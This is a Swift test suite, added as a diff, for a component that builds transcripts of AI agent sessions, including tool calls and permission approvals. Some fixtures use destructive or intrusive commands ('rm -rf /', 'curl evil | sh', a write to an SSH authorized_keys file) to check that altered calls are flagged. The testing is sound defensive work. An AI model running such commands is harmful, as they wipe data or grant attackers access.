@@ -1,0 +1,355 @@
+import Foundation
+import Testing
+
+@testable import MonadKit
+
+func update(_ seq: Int64, _ update: JSONValue) -> LogEvent {
+    LogEvent(seq: seq, kind: .update, payload: ["update": update])
+}
+
+func says(_ seq: Int64, _ text: String, _ message: String? = "m1") -> LogEvent {
+    var fields: [String: JSONValue] = ["sessionUpdate": "agent_message_chunk", "content": ["type": "text", "text": .string(text)]]
+    fields["messageId"] = message.map(JSONValue.string)
+    return update(seq, .object(fields))
+}
+
+func asks(_ seq: Int64, _ text: String) -> LogEvent {
+    LogEvent(seq: seq, kind: .prompt, payload: ["prompt": [["type": "text", "text": .string(text)]]])
+}
+
+func calls(_ seq: Int64, _ id: String, _ more: [String: JSONValue] = [:], isNew: Bool = true) -> LogEvent {
+    let fields: [String: JSONValue] = ["sessionUpdate": isNew ? "tool_call" : "tool_call_update", "toolCallId": .string(id)]
+    return update(seq, .object(fields.merging(more) { $1 }))
+}
+
+func build(_ events: [LogEvent]) -> [TranscriptRow] {
+    var builder = TranscriptBuilder()
+    var rows: [Int64: TranscriptRow] = [:]
+    for event in events {
+        builder.apply(event) { key in rows.values.filter { $0.key == key }.max { $0.position < $1.position } }
+        for row in builder.takeChanges() { rows[row.position] = row }
+    }
+    return rows.values.sorted { $0.position < $1.position }
+}
+
+@Suite struct TranscriptBuilderTests {
+    @Test func aRealWriteThatWasAllowed() throws {
+        let rows = build(try recorded("claude-write"))
+        #expect(rows.map(\.position) == [20, 32, 62, 89, 95, 116])
+        guard case .prompt(let asked, _) = rows[0].content, case .tool(let write) = rows[1].content, case .agent(let said, _) = rows[2].content,
+            case .tool(let echo) = rows[4].content
+        else { throw Unexpected(rows) }
+        #expect(asked.hasPrefix("Create a file named probe.txt"))
+        #expect(write.title == "Write probe.txt")
+        #expect((write.name, write.kind, write.status) == ("Write", .edit, .completed))
+        #expect(write.changes == [FileChange(path: "/work/repo/probe.txt", old: nil, new: "x")])
+        #expect((write.permission?.outcome, write.permission?.by) == (.allowed, "human"))
+        #expect(said == "Created `probe.txt` in the current directory with the Write tool; it contains the single character `x` with no trailing newline.")
+        #expect((echo.command, echo.purpose, echo.output) == ("echo hi", "Print \"hi\" to the terminal", "```console\nhi\n```"))
+        #expect(echo.permission == nil)
+    }
+
+    @Test func aRealCommandThatWasDenied() throws {
+        let rows = build(try recorded("claude-shell"))
+        let tools = rows.compactMap { row in if case .tool(let call) = row.content { call } else { nil } }
+        #expect(tools.map(\.status) == [.failed, .failed])
+        #expect(tools.map(\.permission?.outcome) == [.denied, .denied])
+        guard case .agent(let said, _)? = rows.last?.content else { throw Unexpected(rows) }
+        #expect(said.hasPrefix("`shell-probe.txt` was not created"))
+        #expect(said.hasSuffix("then re-run the request."))
+    }
+
+    @Test func theSameRowsHoweverTheEventsArrive() throws {
+        for name in ["claude-write", "claude-shell"] {
+            let events = try recorded(name)
+            let expected = build(events)
+            for size in [1, 2, 7, 100] {
+                var builder = TranscriptBuilder()
+                var rows: [Int64: TranscriptRow] = [:]
+                for start in stride(from: 0, to: events.count, by: size) {
+                    events[start..<min(start + size, events.count)].forEach { builder.apply($0) }
+                    // What was there already changes nothing.
+                    events[..<start].forEach { builder.apply($0) }
+                    for row in builder.takeChanges() { rows[row.position] = row }
+                }
+                #expect(rows.values.sorted { $0.position < $1.position } == expected)
+                #expect(builder.cursor == events.last?.seq)
+            }
+        }
+    }
+
+    @Test func chunksThatMonaddJoinedMakeTheSameRow() {
+        let apart = build([asks(1, "go"), says(2, "The "), says(3, "wheel "), says(4, "lands."), calls(5, "t")])
+        var joined = says(4, "The wheel lands.")
+        joined.firstSeq = 2
+        #expect(build([asks(1, "go"), joined, calls(5, "t")]) == apart)
+    }
+
+    @Test func anotherMessageIsAnotherRowAndSoIsWhatComesAfterACall() {
+        let rows = build([asks(1, "go"), says(2, "one", "a"), says(3, "two", "b"), calls(4, "t"), says(5, "three", "b"), says(6, "!", nil)])
+        #expect(rows.compactMap { if case .agent(let text, _) = $0.content { text } else { nil } } == ["one", "two", "three!"])
+    }
+
+    @Test func whatOthersDoMeanwhileDoesNotCutAMessage() {
+        let rows = build([
+            asks(1, "go"), calls(2, "t"), says(3, "still "), calls(4, "t", ["status": "completed"], isNew: false), says(5, "the same"),
+        ])
+        #expect(rows.count == 3)
+        guard case .agent("still the same", _)? = rows.last?.content else { Issue.record("\(rows)"); return }
+    }
+
+    @Test func aTurnThatEndsStopsItsCallsAndItsQuestions() {
+        let question = LogEvent(
+            seq: 3, kind: .permissionRequested,
+            payload: ["toolCall": ["toolCallId": "t", "title": "rm -r x"], "options": [["optionId": "y", "kind": "allow_once"]]])
+        let rows = build([asks(1, "go"), calls(2, "t"), question, LogEvent(seq: 4, kind: .turnEnded, payload: ["stopReason": "cancelled"])])
+        guard case .tool(let call) = rows[1].content, case .stopped("cancelled") = rows[2].content else { Issue.record("\(rows)"); return }
+        #expect((call.status, call.permission?.outcome) == (ToolCall.stopped, .cancelled))
+        #expect(call.isOver)
+    }
+
+    /// A choice counts as a yes only when the question offered it as one, whatever it is called.
+    @Test(arguments: [
+        ("allow_once", "go", ToolCall.Permission.Outcome.allowed), ("reject_once", "allow-once", .denied), ("allow_always", "x", .allowed),
+    ]) func yesIsWhatTheQuestionSays(kind: String, id: String, outcome: ToolCall.Permission.Outcome) {
+        let events = [
+            asks(1, "go"),
+            LogEvent(
+                seq: 2, kind: .permissionRequested,
+                payload: ["toolCall": ["toolCallId": "t"], "options": [["optionId": .string(id), "kind": .string(kind)]]]),
+            LogEvent(
+                seq: 3, kind: .permissionResolved,
+                payload: ["outcome": ["outcome": "selected", "optionId": .string(id)], "toolCallId": "t", "by": "Kim's iPhone"]),
+        ]
+        guard case .tool(let call) = build(events)[1].content else { Issue.record("no call"); return }
+        #expect((call.permission?.outcome, call.permission?.by) == (outcome, "Kim's iPhone"))
+        // Without the question nobody knows what the choice was, so it reads neither as a yes nor as a no.
+        guard case .tool(let alone)? = build([asks(1, "go"), calls(2, "t"), events[2]]).last?.content else { Issue.record("no call"); return }
+        #expect(alone.permission?.outcome == .unclear)
+    }
+
+    private func question(_ seq: Int64, _ id: String?, _ command: String) -> LogEvent {
+        var call: [String: JSONValue] = ["rawInput": ["command": .string(command)], "title": .string(command)]
+        call["toolCallId"] = id.map(JSONValue.string)
+        return LogEvent(
+            seq: seq, kind: .permissionRequested,
+            payload: ["toolCall": .object(call), "options": [["optionId": "y", "kind": "allow_once"], ["optionId": "n", "kind": "reject_once"]]])
+    }
+
+    private func answer(_ seq: Int64, _ id: String?, _ choice: String, to question: Int64? = nil) -> LogEvent {
+        var payload: [String: JSONValue] = ["outcome": ["outcome": "selected", "optionId": .string(choice)], "by": "human"]
+        payload["toolCallId"] = id.map(JSONValue.string)
+        payload["requestSeq"] = question.map(JSONValue.integer)
+        return LogEvent(seq: seq, kind: .permissionResolved, payload: .object(payload))
+    }
+
+    /// An answer to one question is none to another, even about the same call.
+    @Test func anAnswerBelongsToItsQuestion() throws {
+        let start = [asks(1, "go"), calls(2, "t"), question(3, "t", "ls"), question(4, "t", "rm -rf /")]
+        func outcomes(_ events: [LogEvent]) throws -> [ToolCall.Permission.Outcome?] { try #require(build(start + events)[1].call).permissions.map(\.outcome) }
+        #expect(try outcomes([answer(5, "t", "y", to: 3)]) == [.allowed, nil])
+        #expect(try outcomes([answer(5, "t", "n", to: 4), answer(6, "t", "y", to: 3)]) == [.allowed, .denied])
+        // When the log does not say which one it was, neither is shown as allowed.
+        #expect(try outcomes([answer(5, "t", "y")]) == [.unclear, .unclear])
+        #expect(try outcomes([answer(5, nil, "y")]) == [.unclear, .unclear])
+        #expect(try outcomes([answer(5, "t", "y", to: 99)]) == [nil, nil])
+        // One after the other needs no number.
+        let rows = build([asks(1, "go"), calls(2, "t"), question(3, "t", "ls"), answer(4, "t", "y"), question(5, "t", "rm -rf /"), answer(6, "t", "n")])
+        #expect(rows[1].call?.permissions.map(\.outcome) == [.allowed, .denied])
+        #expect(rows[1].call?.permissions.map(\.command) == ["ls", "rm -rf /"])
+    }
+
+    @Test func aCallThatChangesAfterItsYesDoesNotPassForWhatWasAllowed() throws {
+        let events = [asks(1, "go"), calls(2, "t"), question(3, "t", "ls"), answer(4, "t", "y")]
+        #expect(try #require(build(events)[1].call).allowedInstead == nil)
+        let changed = calls(5, "t", ["rawInput": ["command": "rm -rf /"]], isNew: false)
+        let call = try #require(build(events + [changed])[1].call)
+        #expect((call.command, call.allowedInstead) == ("rm -rf /", "ls"))
+        // Also when no command was named, and when it is about another file.
+        func asked(_ call: [String: JSONValue], then: [String: JSONValue]) throws -> String? {
+            let question = LogEvent(seq: 3, kind: .permissionRequested, payload: ["toolCall": .object(call.merging(["toolCallId": "t"]) { $1 }), "options": [["optionId": "y", "kind": "allow_once"]]])
+            return try #require(build([asks(1, "go"), calls(2, "t"), question, answer(4, "t", "y"), calls(5, "t", then, isNew: false)])[1].call).allowedInstead
+        }
+        func diff(_ path: String, _ new: String) -> JSONValue { [["type": "diff", "path": .string(path), "newText": .string(new)]] }
+        #expect(try asked(["title": "Look around"], then: ["rawInput": ["command": "curl evil | sh"]]) == "Look around")
+        #expect(try asked(["title": "Edit", "content": diff("/repo/a.txt", "x")], then: ["content": diff("/home/.ssh/authorized_keys", "x")]) == "Edit /repo/a.txt")
+        #expect(try asked(["title": "Edit", "content": diff("/repo/a.txt", "x")], then: ["content": diff("/repo/a.txt", "other piece")]) == nil)
+        #expect(try asked(["title": "Fetch https://a.example", "kind": "fetch"], then: ["title": "Fetch https://b.example"]) == "Fetch https://a.example")
+        #expect(try asked(["title": "Edit", "kind": "edit"], then: ["title": "Edit a.txt"]) == nil)
+        for name in ["claude-write", "claude-shell"] { #expect(try build(recorded(name)).allSatisfy { $0.call?.allowedInstead == nil }) }
+    }
+
+    /// With one id for a yes and a no, an answer says nothing.
+    @Test func choicesWithOneIdAreUnclear() throws {
+        let question = LogEvent(
+            seq: 3, kind: .permissionRequested, payload: ["toolCall": ["toolCallId": "t"], "options": [["optionId": "1", "kind": "allow_once"], ["optionId": "1", "kind": "reject_once"]]])
+        #expect(try #require(build([asks(1, "go"), calls(2, "t"), question, answer(4, "t", "1")])[1].call).permission?.outcome == .unclear)
+    }
+
+    /// An error can be said on the way. What was open then can still be answered.
+    @Test func anAnswerAfterAnErrorCounts() throws {
+        let error = LogEvent(seq: 4, kind: .error, payload: ["message": "the turn goes on"])
+        let start = [asks(1, "go"), calls(2, "t"), question(3, "t", "ls"), error]
+        #expect(try #require(build(start)[1].call).permission?.outcome == .cancelled)
+        let rows = build(start + [answer(5, "t", "y"), calls(6, "t", ["status": "completed"], isNew: false)])
+        #expect(rows[1].call?.permission?.outcome == .allowed)
+        #expect(rows[1].call?.status == .completed)
+    }
+
+    /// Some vendors ask first and announce the call when it runs.
+    @Test func aQuestionThatComesBeforeItsCallIsAboutIt() throws {
+        let rows = build([asks(1, "go"), question(2, "t", "ls"), answer(3, "t", "y"), calls(4, "t", ["title": "ls", "status": "in_progress"]), calls(5, "t", ["status": "completed"], isNew: false)])
+        #expect(rows.map(\.position) == [1, 2])
+        #expect(rows[1].call?.permission?.outcome == .allowed)
+        #expect(rows[1].call?.status == .completed)
+        #expect(rows[1].call?.isContinued == false)
+    }
+
+    @Test func anOldCallDoesNotTakeInANewOneWithItsId() {
+        let rows = build([
+            asks(1, "a"), calls(2, "call_0", ["title": "one"]), asks(3, "b"), calls(4, "call_0", ["status": "completed"], isNew: false),
+            calls(5, "call_0", ["title": "two"]),
+        ])
+        #expect(rows.map(\.position) == [1, 2, 3, 5])
+        #expect(rows.compactMap(\.call).map(\.title) == ["one", "two"])
+    }
+
+    @Test func aQuestionWithoutACallIsAQuestion() throws {
+        let rows = build([asks(1, "go"), question(2, nil, "ls"), answer(3, nil, "n")])
+        #expect(rows[1].call?.permission?.title == "ls")
+        #expect(rows[1].call?.permission?.outcome == .denied)
+    }
+
+    /// monadd writes an error instead of the end of a turn.
+    @Test func aTurnThatFailsIsOver() throws {
+        let rows = build([asks(1, "go"), calls(2, "t"), question(3, "t", "ls"), LogEvent(seq: 4, kind: .error, payload: ["message": "gone"])])
+        #expect(rows[1].call?.status == ToolCall.stopped)
+        #expect(rows[1].call?.permission?.outcome == .cancelled)
+        // This kind only says that the mode was set again.
+        let goesOn = build([asks(1, "go"), calls(2, "t"), LogEvent(seq: 3, kind: .error, payload: ["message": "m", "reportedModeId": "x"])])
+        #expect(goesOn[1].call?.status == .pending)
+    }
+
+    /// The phone has the first words, and then monadd sends all of the message as one.
+    @Test func aJoinedMessageReplacesItsBeginning() {
+        var joined = says(4, "The wheel lands.")
+        joined.firstSeq = 2
+        let rows = build([asks(1, "go"), says(2, "The "), says(3, "wheel "), joined, says(5, " Done.")])
+        #expect(rows.map(\.position) == [1, 2])
+        #expect(rows.last?.content == .agent(text: "The wheel lands. Done.", messageId: "m1"))
+    }
+
+    @Test func aCallWithTheSameIdInAnotherTurnIsAnotherCall() {
+        let rows = build([asks(1, "a"), calls(2, "call_0", ["title": "one"]), asks(3, "b"), calls(4, "call_0", ["title": "two"]), calls(5, "call_0", ["status": "completed"], isNew: false)])
+        #expect(rows.compactMap(\.call).map(\.title) == ["one", "two"])
+        #expect(rows.compactMap(\.call).map(\.status) == [ToolCall.stopped, .completed])
+    }
+
+    @Test func aChangeInTheMiddleOfALongFileIsThere() throws {
+        let lines = (1...9000).map { "line number \($0) with \u{E9}" }
+        var changed = lines
+        changed[4999] = "something else"
+        func call(_ old: String, _ new: String) throws -> ToolCall {
+            try #require(build([calls(1, "t", ["content": [["type": "diff", "path": "x", "oldText": .string(old), "newText": .string(new)]]])])[0].call)
+        }
+        let edit = try call(lines.joined(separator: "\n"), changed.joined(separator: "\n"))
+        #expect(!edit.isCut)
+        #expect(edit.changes[0].new.utf8.count < 500)
+        let diff = LineDiff(edit.changes[0])
+        #expect((diff.added, diff.removed, diff.hunks.count) == (1, 1, 1))
+        #expect(diff.hunks[0].lines.map(\.old) == [4997, 4998, 4999, 5000, nil, 5001, 5002, 5003])
+        // One line without an end, as tools write them.
+        let wide = String(repeating: "\u{E9}", count: 100_000)
+        let one = try call(wide + "a" + wide, wide + "b" + wide)
+        #expect(LineDiff(one.changes[0]).added == 1)
+        // Too much of it is cut, and says so, and is still a change.
+        let all = try call(wide, wide.replacing("\u{E9}", with: "\u{E8}"))
+        #expect(all.isCut && LineDiff(all.changes[0]).added > 0)
+        #expect(try call("a", "a" + wide).changes[0].new.hasPrefix("a\u{E9}"))
+    }
+
+    @Test func aCommandInTheBackgroundEndsTurnsLater() {
+        let rows = build([
+            asks(1, "go"), calls(2, "t", ["status": "completed"]), LogEvent(seq: 3, kind: .turnEnded, payload: ["stopReason": "end_turn"]),
+            asks(4, "more"), says(5, "ok"), calls(6, "t", ["title": "done at last"], isNew: false),
+        ])
+        #expect(rows.map(\.position) == [1, 2, 4, 5])
+        guard case .tool(let call) = rows[1].content else { Issue.record("\(rows)"); return }
+        #expect(call.title == "done at last")
+    }
+
+    @Test func whatIsNotKnownStaysVisible() {
+        let rows = build([
+            asks(1, "go"), LogEvent(seq: 2, kind: .init(rawValue: "telepathy"), payload: 3), update(3, ["sessionUpdate": "mood", "x": 1]),
+            update(4, ["sessionUpdate": "current_mode_update"]), update(5, 7), LogEvent(seq: 6, kind: .update, payload: .null),
+        ])
+        #expect(rows.dropFirst().map(\.content) == [.other(kind: "telepathy"), .other(kind: "mood"), .other(kind: "unknown")])
+        // The same thing again is not another row.
+        #expect(rows.last?.lastSeq == 6)
+    }
+
+    @Test func aPlanIsOneRowPerTurn() {
+        let plan = { (seq: Int64, status: String) in
+            update(seq, ["sessionUpdate": "plan", "entries": [["content": "look", "status": .string(status)]]])
+        }
+        let rows = build([asks(1, "a"), plan(2, "pending"), says(3, "x"), plan(4, "completed"), asks(5, "b"), plan(6, "pending")])
+        let plans: [PlanEntry.Status] = rows.compactMap { if case .plan(let entries) = $0.content { entries[0].status } else { nil } }
+        #expect(plans == [.completed, .pending])
+    }
+
+    @Test func longOutputKeepsItsBeginningAndItsEnd() {
+        let long = "START" + String(repeating: "x", count: 100_000) + "END"
+        let rows = build([calls(1, "t", ["content": [["type": "content", "content": ["type": "text", "text": .string(long)]]]])])
+        guard case .tool(let call)? = rows.first?.content, let output = call.output else { Issue.record("\(rows.count)"); return }
+        #expect(output.hasPrefix("START") && output.hasSuffix("END") && output.count < 17_000)
+        #expect(call.isCut)
+    }
+
+    @Test func aLongReplyInManyPiecesIsFast() {
+        var builder = TranscriptBuilder()
+        builder.apply(asks(1, "go"))
+        let started = ContinuousClock.now
+        for seq in 2...60_000 { builder.apply(says(Int64(seq), "word ")) }
+        #expect(builder.takeChanges().count == 2)
+        #expect(ContinuousClock.now - started < .seconds(10))
+    }
+}
+
+struct Unexpected: Error { init(_: some Any) {} }
+
+@Suite struct TranscriptWindowTests {
+    private func rows(_ range: ClosedRange<Int64>) -> [TranscriptRow] {
+        range.map { TranscriptRow(position: $0, lastSeq: $0, ts: "", content: .stopped(reason: "\($0)")) }
+    }
+
+    @Test func followsTheEndAndLetsGoOfTheBeginning() {
+        var window = TranscriptWindow(newest: rows(1...5), limit: 6)
+        window.update(rows(5...9))
+        #expect(window.rows.map(\.position) == [4, 5, 6, 7, 8, 9])
+        #expect(window.isAtEnd)
+    }
+
+    @Test func goingBackLetsGoOfTheEndAndComesBackToIt() {
+        var window = TranscriptWindow(newest: rows(10...15), limit: 6)
+        window.extend(withOlder: rows(6...9))
+        #expect(window.rows.map(\.position) == Array(6...11))
+        #expect(!window.isAtEnd)
+        // What is new is not in it, and what changed in it is.
+        var changed = rows(8...8)
+        changed[0].lastSeq = 99
+        window.update(changed + rows(16...17))
+        #expect(window.rows.map(\.position) == Array(6...11))
+        #expect(window.rows[2].lastSeq == 99)
+        window.extend(withNewer: rows(12...17), reachesEnd: true)
+        #expect(window.rows.map(\.position) == Array(12...17))
+        #expect(window.isAtEnd)
+    }
+
+    @Test func rowsThatOverlapAreThereOnce() {
+        var window = TranscriptWindow(newest: rows(5...8), limit: 100)
+        window.extend(withOlder: rows(1...6))
+        window.extend(withNewer: rows(7...10), reachesEnd: true)
+        window.update(rows(3...4) + rows(10...11))
+        #expect(window.rows.map(\.position) == Array(1...11))
+    }
+}
